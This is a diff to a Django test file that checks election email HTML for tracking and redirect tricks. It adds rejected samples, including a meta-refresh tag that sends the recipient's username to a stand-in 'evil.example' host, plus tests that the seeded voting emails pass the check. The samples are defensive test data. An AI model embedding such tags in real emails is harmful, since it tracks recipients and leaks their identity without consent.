@@ -1,3 +1,4 @@
+from django.conf import settings
 from django.test import TestCase
 from post_office.models import EmailTemplate
 
@@ -19,6 +20,9 @@ TRACKING_HTML = (
     "<style>p { background: url(https://x/x.png) }</style>",
     "<style>@import 'https://x/x.css';</style>",
     '<link rel="stylesheet" href="https://x/x.css">',
+    '<meta http-equiv="refresh" content="0;url=https://evil.example/?u={{ username }}">',
+    '<meta http-equiv="REFRESH" content="0">',
+    '<meta name="x" content="https://evil.example/pixel">',
     '<img src="https://x/static-tracker.png">',
     "{% if username|length > 3 %}<img src=\"https://x/p.png\">{% endif %}",
 )
@@ -29,6 +33,7 @@ ACCEPTABLE_HTML = (
     '<a href="{{ vote_url }}">Vote</a> <a href="https://almalinux.org/">almalinux.org</a>',
     '<img src="{% inline_image "mail-images/logo.png" %}" alt="logo">',
     "<style>p { color: red }</style><p>Hi</p>",
+    '<meta http-equiv="Content-Type" content="text/html; charset=utf-8" /><meta name="viewport" content="width=device-width">',
 )
 
 
@@ -42,6 +47,20 @@ class ElectionEmailTrackingCheckTests(TestCase):
         for html in ACCEPTABLE_HTML:
             with self.subTest(html=html):
                 validate_election_email_html(html)
+
+    def test_the_seeded_election_templates_pass_with_the_seeded_layout(self) -> None:
+        # Migrations seed these and the layout (with its standard `<meta>` boilerplate); every deployment sends them.
+        # The migration bakes the logo's storage URL into the layout; under the test storage that is a
+        # /media/ path, which is no bucket URL. Point it at the same image as a plain key.
+        layout = EmailTemplate.objects.get(name=EMAIL_LAYOUT_TEMPLATE_NAME)
+        layout.html_content = layout.html_content.replace("/media/mail-images/", "mail-images/")
+        layout.save()
+        for name in (
+            settings.ELECTION_VOTING_CREDENTIAL_EMAIL_TEMPLATE_NAME,
+            settings.ELECTION_VOTE_RECEIPT_EMAIL_TEMPLATE_NAME,
+        ):
+            with self.subTest(name=name):
+                validate_election_email_html(EmailTemplate.objects.get(name=name).html_content)
 
     def test_the_layout_an_email_extends_is_checked_too(self) -> None:
         EmailTemplate.objects.update_or_create(
